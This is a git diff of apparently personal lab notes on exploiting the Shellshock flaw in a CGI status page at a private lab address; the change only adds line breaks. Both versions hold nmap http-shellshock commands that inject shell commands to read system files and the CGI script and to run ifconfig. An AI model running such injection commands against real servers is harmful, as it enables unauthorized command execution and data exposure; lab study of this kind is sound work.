@@ -37,9 +37,9 @@ on the cupcake website, go to server status report and the url relates to cgi-bi
 1st: runs whoami <br>
 2nd: runs uname for kernal version
 
-`sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/cat /etc/password" 10.0.5.23` <br>
-`sudo nmap -sV -p 80 --script http-shellshock -script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/cat /var/www/cgi-bin/status" 10.0.5.23` <br>
-`sudo nmap -sV -p 80 --script http-shellshock -script-args uri=/cgi-bin/status,cmd="echo ; echo ; /sbin/ifconfig" 10.0.5.23`
+<br> `sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/cat /etc/password" 10.0.5.23` <br>
+<br> `sudo nmap -sV -p 80 --script http-shellshock -script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/cat /var/www/cgi-bin/status" 10.0.5.23` <br>
+<br>`sudo nmap -sV -p 80 --script http-shellshock -script-args uri=/cgi-bin/status,cmd="echo ; echo ; /sbin/ifconfig" 10.0.5.23`
 
 1st: contents of /etc/passwd <br>
 2nd: status cgi <br>
